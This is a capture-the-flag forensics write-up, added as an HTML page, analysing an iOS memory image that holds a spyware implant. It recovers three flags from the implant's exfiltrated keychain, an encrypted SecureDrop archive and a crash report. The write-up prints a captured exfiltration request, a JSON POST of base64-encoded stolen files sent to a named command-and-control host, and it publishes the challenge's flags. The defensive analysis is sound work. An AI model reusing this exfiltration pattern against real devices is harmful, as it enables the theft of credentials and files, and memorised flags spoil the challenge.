@@ -1,0 +1,462 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8" />
+<meta name="viewport" content="width=device-width, initial-scale=1.0" />
+<title>Public Money, Public Exploits · platypwnies 2026 writeup · NXT_CTFS</title>
+<meta name="description" content="A 6 GiB iOS memory image holds spyware exfil POSTs; three flags come from a decrypted SecureDrop archive, a crash-report register dump, and a flag rendered as pixels in a cached JPEG." />
+<link rel="icon" href="../images/brand/logo-v2.png" type="image/png" />
+<link rel="stylesheet" href="../css/fonts.css?v=80d02232" />
+<link rel="stylesheet" href="../css/base.css?v=158fffd0" />
+<link rel="stylesheet" href="../css/components.css?v=2f973cf7" />
+<link rel="stylesheet" href="../css/pages.css?v=15906e9c" />
+<script>document.documentElement.classList.add('js');</script>
+</head>
+<body>
+
+<nav class="nav" id="nav">
+  <div class="container nav-inner">
+    <div class="nav-id">
+      <a href="../index.html#top" class="brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span class="brand-name">NXT_CTFS</span>
+      </a>
+    </div>
+    <div class="nav-links">
+      <a href="../writeups.html" class="is-active">writeups</a>
+      <a href="../index.html#team">team</a>
+      <a href="../index.html#shell">try a box</a>
+      <a href="../index.html#join">join</a>
+    </div>
+    <div class="nav-cta">
+      <a href="../index.html#join" class="btn btn-secondary">Join us</a>
+      <button class="nav-toggle" id="navToggle" aria-label="Toggle menu" aria-expanded="false">
+        <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2" stroke-linecap="round">
+          <line x1="4" y1="7" x2="20" y2="7"></line>
+          <line x1="4" y1="12" x2="20" y2="12"></line>
+          <line x1="4" y1="17" x2="20" y2="17"></line>
+        </svg>
+      </button>
+    </div>
+  </div>
+  <div class="mobile-panel" id="mobilePanel">
+    <a href="../writeups.html">writeups</a>
+    <a href="../index.html#team">team</a>
+    <a href="../index.html#shell">try a box</a>
+    <a href="../index.html#join">join</a>
+  </div>
+</nav>
+
+<div class="wu-progress" aria-hidden="true"><div class="wu-progress-bar" id="wuProgress"></div></div>
+  <main class="page-main container" id="top">
+  <nav class="crumbs" aria-label="Breadcrumb"><a href="../index.html#top">nxt_ctfs</a> <span aria-hidden="true">/</span> <a href="../writeups.html">writeups</a> <span aria-hidden="true">/</span> <a href="../events/platypwnies-2026.html">platypwnies-2026</a> <span aria-hidden="true">/</span> <span>public-money</span></nav>
+
+  <header class="page-head">
+    
+    <div class="page-head-body">
+      <h1>Public Money, Public Exploits <span class="page-sub">iOS RAM image, spyware exfil</span></h1>
+      <div class="page-meta"><span class="wu-cat wu-cat-forensics">forensics</span></div>
+      
+      <div class="wu-flagrow">
+        <span class="wu-flagrow-k">flag</span>
+        <code id="wuFlag">PP{n3x7_573p_publ1c_c0d3!_0p3n_y0ur_f0r3n51c5_pr_n0w::f7a4d9a3}</code>
+        <button type="button" class="wu-copy" data-copy="#wuFlag" aria-label="Copy flag">copy</button>
+      </div>
+    </div>
+  </header>
+
+    <div class="wu-layout">
+    <article class="wu-article">
+<blockquote>
+<p><code>PP{n3x7_573p_publ1c_c0d3!_0p3n_y0ur_f0r3n51c5_pr_n0w::f7a4d9a3}</code></p>
+</blockquote>
+<p><img src="../images/writeups/public-money-hero.jpg" alt="The recovered Eastside Courier hero image, reassembled from eight RAM pages" width="1000" height="1000" loading="lazy"></p>
+<p><img src="../images/writeups/public-money-caption.png" alt="The hero image&amp;#39;s caption band, which reads the flag as pixels" width="1200" height="240" loading="lazy"></p>
+<p><em>A difficulty-3 forensics monster: a 6 GiB iOS RAM image, three flags, and a final one that is not a byte string anywhere in the dump — it is drawn as pixels.</em></p>
+<h2 id="summary"><a class="wu-anchor" href="#summary" aria-hidden="true">#</a>Summary</h2>
+<p>We were handed a single file: <code>raw.zst</code> (817,091,649 B), which decompresses to a
+<strong>6,184,501,248-byte (6.18 GiB) Apple &quot;Virtual Research Device&quot; memory image</strong>
+(<code>vresearch101</code>) — <code>ctf.raw</code> — sha256 of the <code>.zst</code> is
+<code>15479ddfcf19de3fcf30d0f666df83354eb6bfa79c41826544b50eff1f314d65</code>. It is <strong>RAM, not a disk
+image</strong>: it holds a jailbroken &quot;vphone&quot; iOS 18.4 environment (roothide <code>/var/jb</code>,
+SSLKillSwitch2, <code>com.vphone.*</code> control channel) plus the <strong>P7 &quot;DarkSword&quot; iOS spyware
+variant</strong> injected into the journalist&#39;s phone.</p>
+<p>The task framing is &quot;stop this variant from stealing your secrets&quot;, i.e. read the
+implant&#39;s theft. The decisive move is not a deep exploit — it is recognising that the
+implant exfiltrates each stolen file as a plaintext <code>POST /stats</code> JSON request whose <code>data</code>
+field is base64. Several of those requests (socket / NSURLSession buffers) are still in RAM
+verbatim. Decoding them recovers the stolen keychain, the OpenSSL SecureDrop archive, and a crash
+report — and each of those yields a flag.</p>
+<p>Three flags exist. We submitted <strong>two</strong> during the live event (the platform shows the
+challenge as <strong>2/3</strong>). The third was found <strong>after the event, in a post-mortem replay</strong>, and
+the reason it took an extra pass is the single most instructive part of this challenge: the
+flag was never a string in memory at all — it was <em>rendered as pixels</em> into a browser-cached
+hero JPEG. See <a href="#flag-3--the-flag-that-was-ink-not-bytes-post-mortem">Flag 3</a>.</p>
+<h2 id="flag-1-the-securedrop-archive-live-solve"><a class="wu-anchor" href="#flag-1-the-securedrop-archive-live-solve" aria-hidden="true">#</a>Flag 1 — the SecureDrop archive (live solve)</h2>
+<p><strong>Carrier:</strong> <code>/private/var/mobile/Library/SecureDrop/kassandra-securedrop.enc</code>
+(352-byte OpenSSL <code>Salted__</code> blob, sha256 <code>e31cfcc94adbdf3239690dd8bf3e536dcacdc4fed66463d8cdf84c8daeabe035</code>,
+resident in RAM and duplicated several times).</p>
+<ol>
+<li><p>Grep the whole image for HTTP request lines — this is the whole game:</p>
+<figure class="wu-code" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-1" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-1"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">grep -aob -E <span class="hljs-string">&#x27;(POST|GET|PUT) /[a-z]+ HTTP/1\.[01]&#x27;</span> ctf.raw | <span class="hljs-built_in">head</span></span></span></code></pre>
+      
+    </figure><p>The implant&#39;s exfil calls look like:</p>
+<figure class="wu-code wu-code-output" data-lines="6">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-2" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-2"><code class="language-text">POST /stats HTTP/1.1
+Host: sqwas.shapelie.com:8882
+Content-Type: application/json
+X-Device-UUID: FF3D65BD-0603-5450-B40C-896B2F730867
+
+{&quot;path&quot;:...,&quot;category&quot;:...,&quot;description&quot;:...,&quot;size&quot;:...,&quot;deviceUUID&quot;:...,&quot;data&quot;:&quot;&lt;base64&gt;&quot;}</code></pre>
+      
+    </figure><p><code>artifacts/scripts/src/stats.py</code> parses these and lists path/category/size.
+<code>artifacts/scripts/exfil_decode.py</code> pulls a chosen <code>data</code> field and base64-decodes it.</p>
+</li>
+<li><p>The exfil manifest (9 entries) is:</p>
+<table>
+<thead>
+<tr>
+<th>offset</th>
+<th>path</th>
+<th>category</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>2058144768</td>
+<td><code>/private/var/tmp/persona.kb</code></td>
+<td>keybag</td>
+</tr>
+<tr>
+<td>2058147840</td>
+<td><code>/private/var/tmp/usersession.kb</code></td>
+<td>keybag</td>
+</tr>
+<tr>
+<td>2058150912</td>
+<td><code>/private/var/tmp/keychain_dump.txt</code></td>
+<td>credentials</td>
+</tr>
+<tr>
+<td>2722611200</td>
+<td><code>/private/var/mobile/Library/SecureDrop/kassandra-securedrop.enc</code></td>
+<td>documents</td>
+</tr>
+<tr>
+<td>3245224448</td>
+<td><code>/private/var/tmp/wifi_passwords.txt</code></td>
+<td>credentials</td>
+</tr>
+<tr>
+<td>4167614464</td>
+<td><code>/private/var/tmp/keychain-2.db</code></td>
+<td>keychain</td>
+</tr>
+<tr>
+<td>4567351296</td>
+<td><code>/private/var/mobile/Library/Safari/History.db</code></td>
+<td>browser</td>
+</tr>
+<tr>
+<td>4573102080</td>
+<td><code>.../CrashReporter/mediaplaybackd-2026-10-30-162204.ips</code></td>
+<td>diagnostics</td>
+</tr>
+<tr>
+<td>2386395137</td>
+<td><code>/private/var/mobile/Media/DCIM/100APPLE/IMG_0473.JPG</code></td>
+<td>photos</td>
+</tr>
+</tbody></table>
+</li>
+<li><p>Decode <code>keychain_dump.txt</code> (<code>artifacts/exfil/2058150912_keychain_dump.txt</code>). The stealer
+serialised the keychain to text on-device and uploaded it. The relevant lines:</p>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-3" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-3"><code class="language-text">Service: de.spurweite.securedrop  Account: journalist-interface   Password: Kreuzberg-Ferry-7731
+Service: de.spurweite.securedrop  Account: kassandra-archive.old  Password: Tollwut-Lantern-Hafen-2291   # decoy
+Service: de.spurweite.securedrop  Account: kassandra-archive      Password: Fjord-Fjord-Fjord-2593       # correct</code></pre>
+      
+    </figure></li>
+<li><p>Decrypt the blob with the <code>kassandra-archive</code> password:</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-4" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-4"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">openssl enc -d -aes-256-cbc -md sha256 -pbkdf2 \</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">  -<span class="hljs-keyword">in</span> kassandra-securedrop.enc -pass pass:Fjord-Fjord-Fjord-2593</span></span></code></pre>
+      
+    </figure><p>Exits <strong>0</strong> with valid PKCS#7 padding (we reproduced this: exit 0). Plaintext
+(<code>artifacts/exfil/original_carve/kassandra-securedrop.dec.txt</code>):</p>
+<figure class="wu-code wu-code-output" data-lines="9">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-5" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-5"><code class="language-text">-----SECUREDROP ENCRYPTED ARCHIVE-----
+source: Kassandra
+recipient: I. Korvald (Eastside Courier)
+received: 2026-09-14
+cipher: AES-256-CBC
+
+ministry procurement ledger + signed invoices (3 attachments).
+verification token: PP{n3x7_573p_publ1c_c0d3!_0p3n_y0ur_f0r3n51c5_pr_n0w::f7a4d9a3}
+-----END SECUREDROP ARCHIVE-----</code></pre>
+      
+    </figure><p>The sibling account <code>kassandra-archive.old</code> is a <strong>deliberate decoy</strong>: the same command
+with <code>Tollwut-Lantern-Hafen-2291</code> exits <strong>1</strong> (bad decrypt). This is the author&#39;s
+intended near-miss — do not accept a non-zero-padding &quot;success&quot;.</p>
+</li>
+</ol>
+<blockquote>
+<p><strong>Why the plain greps for <code>PP{</code> failed here:</strong> most userland pages in this RAM image are
+held by the XNU <strong>VM compressor</strong> (WKdm 16 KiB and LZ4 blocks), so a naive
+<code>strings</code>/<code>grep</code> over <code>ctf.raw</code> misses most of userland. That is why the exfil POST bodies
+(which sit in socket buffers <em>uncompressed</em>) are the reliable route. We still wrote both
+carvers — see <a href="#notes--pitfalls">Notes</a> and <code>artifacts/scripts/wkdm_all.c</code>,
+<code>artifacts/scripts/lz4all.c</code> — and swept all 33,920 WKdm + LZ4 pages; they matter
+for completeness, not for these flags.</p>
+</blockquote>
+<hr>
+<h2 id="flag-2-the-crash-report-register-dump-live-solve-user-confirmed"><a class="wu-anchor" href="#flag-2-the-crash-report-register-dump-live-solve-user-confirmed" aria-hidden="true">#</a>Flag 2 — the crash-report register dump (live solve, user-confirmed)</h2>
+<p><strong>Carrier:</strong> <code>/private/var/mobile/Library/Logs/CrashReporter/mediaplaybackd-2026-10-30-162204.ips</code>
+(11,410 B), exfiltrated as category <code>diagnostics</code> and present verbatim in RAM.</p>
+<p>The <code>.ips</code> is two JSON documents concatenated (a header object then the body). The
+<strong><code>triggered</code> thread (id 2483)</strong> has an ARM64 register file <code>threadState.x</code>; several slots
+hold the flag, split into <strong>five 64-bit values</strong>. The decode is unusual and is the whole
+puzzle:</p>
+<blockquote>
+<p>each value → <code>to_bytes(8, &#39;little&#39;)</code> → <strong>reverse the 8 bytes</strong> (i.e. render big-endian),
+then concatenate.</p>
+</blockquote>
+<p>Equivalently, read each register as a <button type="button" class="wu-gloss" data-def="A byte order where the least-significant byte is stored first.">little-endian</button> u64 and print its bytes in reverse:</p>
+<figure class="wu-code" data-lines="8">
+      <figcaption>
+        
+        <span class="wu-code-lang">python</span>
+        <button type="button" class="wu-copy" data-copy="#code-6" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-6"><code class="language-python"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc"><span class="hljs-keyword">import</span> json</span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">txt = <span class="hljs-built_in">open</span>(<span class="hljs-string">&quot;.../mediaplaybackd-2026-10-30-162204.ips&quot;</span>,<span class="hljs-string">&quot;rb&quot;</span>).read().decode(<span class="hljs-string">&quot;utf-8&quot;</span>,<span class="hljs-string">&quot;replace&quot;</span>)</span></span>
+<span class="wu-line" data-line="3"><span class="wu-ln">3</span><span class="wu-lc">d = json.JSONDecoder(); hdr,i = d.raw_decode(txt); body,_ = d.raw_decode(txt[i:].lstrip())</span></span>
+<span class="wu-line" data-line="4"><span class="wu-ln">4</span><span class="wu-lc">th = [t <span class="hljs-keyword">for</span> t <span class="hljs-keyword">in</span> body[<span class="hljs-string">&quot;threads&quot;</span>] <span class="hljs-keyword">if</span> t.get(<span class="hljs-string">&quot;triggered&quot;</span>)][<span class="hljs-number">0</span>]        <span class="hljs-comment"># id 2483</span></span></span>
+<span class="wu-line" data-line="5"><span class="wu-ln">5</span><span class="wu-lc">vals = [f[<span class="hljs-string">&quot;value&quot;</span>] <span class="hljs-keyword">for</span> f <span class="hljs-keyword">in</span> th[<span class="hljs-string">&quot;threadState&quot;</span>][<span class="hljs-string">&quot;x&quot;</span>] <span class="hljs-keyword">if</span> <span class="hljs-built_in">isinstance</span>(f.get(<span class="hljs-string">&quot;value&quot;</span>), <span class="hljs-built_in">int</span>)]</span></span>
+<span class="wu-line" data-line="6"><span class="wu-ln">6</span><span class="wu-lc">vals = [v <span class="hljs-keyword">for</span> v <span class="hljs-keyword">in</span> vals <span class="hljs-keyword">if</span> v &gt; <span class="hljs-number">0x100000</span>][<span class="hljs-number">1</span>:<span class="hljs-number">6</span>]                     <span class="hljs-comment"># skip the stack pointer</span></span></span>
+<span class="wu-line" data-line="7"><span class="wu-ln">7</span><span class="wu-lc"><span class="hljs-built_in">print</span>(<span class="hljs-string">b&quot;&quot;</span>.join(v.to_bytes(<span class="hljs-number">8</span>,<span class="hljs-string">&quot;little&quot;</span>)[::-<span class="hljs-number">1</span>] <span class="hljs-keyword">for</span> v <span class="hljs-keyword">in</span> vals))</span></span>
+<span class="wu-line" data-line="8"><span class="wu-ln">8</span><span class="wu-lc"><span class="hljs-comment"># b&#x27;PP{y0ur_50urc35_7h31r_74r6375::945fd1c9}&#x27;</span></span></span></code></pre>
+      
+    </figure><p>The five values and their little-endian-reversed renderings (our live run):</p>
+<figure class="wu-code wu-code-output" data-lines="5">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-7" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-7"><code class="language-text">5787261281605349983 -&gt; &quot;PP{y0ur_&quot;
+3832692417043314015 -&gt; &quot;50urc35_&quot;
+3992497357129201460 -&gt; &quot;7h31r_74&quot;
+8229821681275386425 -&gt; &quot;r6375::9&quot;
+3762025644249266557 -&gt; &quot;45fd1c9}&quot;</code></pre>
+      
+    </figure><p><code>artifacts/scripts/ips_deep.py</code> generalises this: it tries every thread, chunk sizes 4/8/16,
+both byte orders — and proves <strong>exactly one</strong> flag-bearing thread exists at any chunk size.</p>
+<hr>
+<h2 id="flag-3-the-flag-that-was-ink-not-bytes-post-mortem"><a class="wu-anchor" href="#flag-3-the-flag-that-was-ink-not-bytes-post-mortem" aria-hidden="true">#</a>Flag 3 — the flag that was INK, not bytes (post-mortem)</h2>
+<p><strong>This flag is not in the live-score line but the artifact is real and the recovery is
+reproducible.</strong> At event close the platform read <strong>2/3</strong> because we never submitted it; we
+recovered it afterwards, and re-verified it directly by reading the pixels (see below).</p>
+<p><strong>Carrier:</strong> the landing-page <strong>hero image</strong> <code>eastside_hero.jpg?v=2</code> sitting in the victim&#39;s
+browser page cache in <code>ctf.raw</code> — a complete <strong>1200×1200 JPEG</strong> whose bottom rows are drawn
+with a caption line reading literally:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-8" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-8"><code class="language-text">asset-id: PP{3v3ry_r34d3r_4_74r637_3v3ry_h34d11n3_4_h00k::cb23f172}</code></pre>
+      
+    </figure><p>= &quot;every reader a target, every headline a hook&quot; (leet: e→3, a→4, t→7, o→0, l→1; <code>h34d11n3</code> = head<strong>l</strong>ine).</p>
+<p>There is <strong>no byte string</strong> anywhere in the image that encodes this — it only exists as
+glyphs in decoded pixels, so <code>strings</code> / base64 / XOR / cipher sweeps can never find it. The
+only read-out is: reassemble → decode → <strong>look at / OCR the caption band</strong>.</p>
+<h3 id="the-greppable-tell-we-and-every-prior-pass-missed"><a class="wu-anchor" href="#the-greppable-tell-we-and-every-prior-pass-missed" aria-hidden="true">#</a>The greppable tell we (and every prior pass) missed</h3>
+<p>The whole landing-page HTML is resident <strong>verbatim</strong> in <code>ctf.raw</code> at file offset
+<strong>5,598,873,582</strong>. One pass names the artifact and its purpose:</p>
+<figure class="wu-code" data-lines="2">
+      <figcaption>
+        
+        <span class="wu-code-lang">bash</span>
+        <button type="button" class="wu-copy" data-copy="#code-9" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-9"><code class="language-bash"><span class="wu-line" data-line="1"><span class="wu-ln">1</span><span class="wu-lc">grep -aob <span class="hljs-string">&#x27;eastside&#x27;</span>     ctf.raw    <span class="hljs-comment"># 22 hits</span></span></span>
+<span class="wu-line" data-line="2"><span class="wu-ln">2</span><span class="wu-lc">grep -aob <span class="hljs-string">&#x27;class=&quot;hero&quot;&#x27;</span> ctf.raw    <span class="hljs-comment"># exact offset 5598873582</span></span></span></code></pre>
+      
+    </figure><p>...and dumps:</p>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">html</span>
+        <button type="button" class="wu-copy" data-copy="#code-10" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-10"><code class="language-html">&lt;img class=&quot;hero&quot; src=&quot;eastside_hero.jpg?v=2&quot; alt=&quot;A smartphone under covert surveillance&quot;&gt;
+&lt;div class=&quot;cap&quot;&gt;The spyware at the end of the chain needs one page view. No download, no prompt,
+  no warning. &lt;span style=&quot;color:#566069&quot;&gt;... Eastside Courier picture desk&lt;/span&gt;&lt;/div&gt;</code></pre>
+      
+    </figure><p>So the artifact name, the fact it is a <em>hero image</em>, and the fact that a <strong>picture-desk
+caption band</strong> exists all sat one grep away the entire time.</p>
+<h3 id="the-page-stitch-replay-executed-verified"><a class="wu-anchor" href="#the-page-stitch-replay-executed-verified" aria-hidden="true">#</a>The page-stitch replay (executed, verified)</h3>
+<p>The JPEG is scattered across eight 16 KiB physical pages. Concatenate them in this order
+(<code>artifacts/scripts/hero_eastside.py</code>):</p>
+<figure class="wu-code wu-code-output" data-lines="8">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-11" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-11"><code class="language-text">0x12585c000   &lt;- SOF0 header page (SOI + FFD8FFE0...)
+0x125858000
+0x125850000
+0x12584c000
+0x125848000
+0xd1cc4000
+0x116a40000
+0xe09bc000   &lt;- tail page (contains FFD9 then non-JPEG bytes)</code></pre>
+      
+    </figure><p>Result: 131,072 B blob; <code>SOI</code> ok; <code>SOF0 @0x9c dims 1200x1200</code>; <code>EOI (FFD9) @0x1dff1</code>.
+Truncate at EOI → <strong>122,867 B clean JPEG</strong>; PIL decodes <strong>all</strong> 1200×1200 with no truncation
+error — the strong signal that this is the complete, correct artifact (unlike the <em>other</em>
+photo, <code>IMG_0473.JPG</code>, which is genuinely cut off).</p>
+<p>Then the caption band is cropped and read
+(<code>artifacts/images/eastside_flagline*.png</code>, <code>flagL.png</code>, <code>flagR.png</code>). We
+transcribed it verbatim from the pixels:</p>
+<figure class="wu-code wu-code-output" data-lines="1">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-12" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-12"><code class="language-text">asset-id: PP{3v3ry_r34d3r_4_74r637_3v3ry_h34d11n3_4_h00k::cb23f172}</code></pre>
+      
+    </figure><p>A ready-to-load composite is <code>artifacts/images/eastside_clean.jpg</code> /
+<code>eastside_full.png</code>.</p>
+<hr>
+<h2 id="flags"><a class="wu-anchor" href="#flags" aria-hidden="true">#</a>Flag(s)</h2>
+<figure class="wu-code wu-code-output" data-lines="3">
+      <figcaption>
+        
+        <span class="wu-code-lang">output</span>
+        <button type="button" class="wu-copy" data-copy="#code-13" aria-label="Copy code">copy</button>
+      </figcaption>
+      <pre id="code-13"><code class="language-text">PP{n3x7_573p_publ1c_c0d3!_0p3n_y0ur_f0r3n51c5_pr_n0w::f7a4d9a3}     # flag 1, live
+PP{y0ur_50urc35_7h31r_74r6375::945fd1c9}                            # flag 2, live (user-confirmed)
+PP{3v3ry_r34d3r_4_74r637_3v3ry_h34d11n3_4_h00k::cb23f172}           # flag 3, POST-MORTEM (not submitted)</code></pre>
+      
+    </figure><p>Platform score at event close: <strong>2/3</strong>. Flag 3&#39;s carrier is pixel-only, so it requires a
+&quot;look at the image&quot; step that no amount of string-matching reaches.</p>
+<hr>
+<h2 id="notes-pitfalls"><a class="wu-anchor" href="#notes-pitfalls" aria-hidden="true">#</a>Notes / Pitfalls</h2>
+<p><strong>The one that cost us the challenge (flag 3):</strong> we modelled &quot;find the flag&quot; as &quot;find the
+right <em>transform of bytes</em> → <code>PP{...}</code>&quot;. Every scanner we wrote — plaintext, base64 ×4
+phases, base32 ×8, ascii85, hex, single-byte XOR, char-code arrays, integer sequences, gzip
+members, 55 carved PDFs, both keybags, cipher hunts — was a byte-pattern matcher. All were
+100 % negative <strong>and all were correct</strong>: there simply is no string. We never enumerated the
+category <em>&quot;flag rendered as pixels&quot;</em>, so no scanner we could have written would ever hit. The
+fix is not a better matcher, it is a wider search-space model. (This lesson is now recorded in
+<code>artifacts/findings/flag3_POSTMORTEM.md</code> and the <code>memory-image-forensics</code> skill.)</p>
+<p><strong>Other things that cost time:</strong></p>
+<ul>
+<li><strong>This is RAM, not a disk.</strong> File offset == guest physical address (iBoot at PA
+<code>0x70000000</code>). Do not try to mount it or run <code>fsck</code>; treat it as a paged memory blob.</li>
+<li><strong>Most userland is VM-compressed.</strong> WKdm 16 KiB (3-word header, 1024-byte 2-bit tag area,
+Apple <code>hashLookupTable</code>) and LZ4 raw blocks. Plaintext greps miss almost all of userland.
+Carvers: <code>artifacts/scripts/wkdm_all.c</code>, <code>artifacts/scripts/lz4all.c</code>
+(plus <code>artifacts/scripts/src/wkdmcarve.c</code>, <code>lz4carve.c</code>). <code>c_segment</code> buffers
+are only <em>virtually</em> contiguous — ARM64 L3 page tables are in the image
+(<code>artifacts/scripts/src/ptscan.py</code>) to restore virtual order before carving.</li>
+<li><strong>Silent-drop bugs are the real enemy of a negative result.</strong> Auditing the inherited
+scanners found: keyword gates in the LZ4/WKdm hit-writers (dropped pages), a carver that
+skipped bytes after each hit (missed nested blocks), hit caps (60/50/40/30 — everything
+past the cap never examined), <code>to_bytes(8,&#39;little&#39;)</code> where flag 2&#39;s real encoding is
+big-endian, and shape filters that required <code>_</code> or <code>::</code> and silently dropped tokens. Fix
+these before trusting any &quot;nothing found.&quot;</li>
+<li><strong>The decoy password.</strong> <code>kassandra-archive.old</code> decrypts to <em>nothing</em> (exit 1). Always
+require PKCS#7-valid padding / exit 0.</li>
+<li><strong>The two <code>.ips</code> files are decoys of each other.</strong> Only <code>mediaplaybackd</code> (11,410 B,
+<code>triggered:true</code>) carries a flag. <code>SiriSearchFeedback-*.ips</code> are <strong>340 bytes</strong> —
+header-only, nowhere for a flag to live. Don&#39;t chase them.</li>
+<li><strong><code>IMG_0473.JPG</code> is truncated, not stego.</strong> Content occupies only the top ~200 of 1170
+rows; the rest is libjpeg&#39;s flat-128 fill for missing MCUs, not hidden data. All five base64
+copies overlap the same 12 KB prefix. (By contrast the <em>hero</em> image decodes completely —
+that difference is the tell.)</li>
+<li><strong><code>src/assets/sky</code> zip</strong> carved from the image is an iOS system asset bundle (149 MB), not
+an artifact; ignore it.</li>
+<li><strong>The per-flag hint text was unreachable.</strong> The platform&#39;s <code>GET /v1/challenges/publicexploits</code>
+returns <strong>HTTP 500</strong>, so the flag-3 label (which normally names the expected artifact) could
+not be read programmatically. It is visible in the logged-in web UI — and almost certainly
+says the flag is in the cached hero image. Reading it earlier would have redirected the
+whole second half of the hunt. This is the single cheapest unblock and we under-prioritised it.</li>
+</ul>
+<p><strong>CTF interoperability adjustments</strong> (the author&#39;s note): the real P7/DarkSword variant uses
+<code>/result</code> and <code>/war</code> with a different C2; this build uses <code>POST /stats</code>, C2
+<code>sqwas.shapelie.com:8882</code>, delivery server <code>http://192.168.64.1:8080/assets/</code>, and filenames
+<code>keychain_dump.txt</code> / <code>wifi_passwords.txt</code>. IOC greps for the public toolkit names
+(<code>c2_agent</code>, <code>keychain_c2_dump</code>, <code>/beacon</code>) return nothing because of these renames.</p>
+<hr>
+
+    </article>
+    <nav class="wu-toc" aria-label="On this page">
+        <button type="button" class="wu-toc-toggle" aria-expanded="false">On this page</button>
+        <p class="wu-toc-h">On this page</p>
+        <ol><li><a href="#summary">Summary</a></li><li><a href="#flag-1-the-securedrop-archive-live-solve">Flag 1 — the SecureDrop archive (live solve)</a></li><li><a href="#flag-2-the-crash-report-register-dump-live-solve-user-confirmed">Flag 2 — the crash-report register dump (live solve, user-confirmed)</a></li><li><a href="#flag-3-the-flag-that-was-ink-not-bytes-post-mortem">Flag 3 — the flag that was INK, not bytes (post-mortem)</a><ol class="wu-toc-sub"><li><a href="#the-greppable-tell-we-and-every-prior-pass-missed">The greppable tell we (and every prior pass) missed</a></li><li><a href="#the-page-stitch-replay-executed-verified">The page-stitch replay (executed, verified)</a></li></ol></li><li><a href="#flags">Flag(s)</a></li><li><a href="#notes-pitfalls">Notes / Pitfalls</a></li></ol>
+      </nav>
+  </div>
+
+  <nav class="wu-pager" aria-label="More writeups">
+    <a class="wu-pager-link wu-pager-prev" href="platypals.html"><span class="wu-pager-dir">&larr; Previous</span><span class="wu-pager-name">PlatyPals</span></a>
+    <a class="wu-pager-link wu-pager-next" href="referral-program.html"><span class="wu-pager-dir">Next &rarr;</span><span class="wu-pager-name">Referral Program</span></a>
+  </nav>
+</main>
+
+<footer class="footer container">
+  <div class="footer-grid">
+    <div>
+      <a href="../index.html#top" class="footer-brand">
+        <img src="../images/brand/logo-v2.png" alt="NXT_CTFS logo" />
+        <span>NXT_CTFS</span>
+      </a>
+      <p class="footer-tag">A team built around curiosity, persistence, and the occasional 3am breakthrough.</p>
+    </div>
+    <div class="footer-col">
+      <h4>Connect</h4>
+      <a href="https://discord.gg/AnmfSNMvS" target="_blank" rel="noopener noreferrer">Discord</a>
+      <a href="https://github.com/HappyCPPD/NxT-s-Team-Library" target="_blank" rel="noopener noreferrer">GitHub</a>
+      <a href="https://ctftime.org/team/442864" target="_blank" rel="noopener noreferrer">CTFtime</a>
+    </div>
+  </div>
+  <div class="footer-bottom">
+    <span>&copy; 2026 NXT_CTFS. All rights reserved.</span>
+    <span class="footer-hint">Two flags on this page. One is in the sandbox.</span>
+  </div>
+</footer>
+
+<script src="../js/script.js?v=f4895203"></script>
+</body>
+</html>
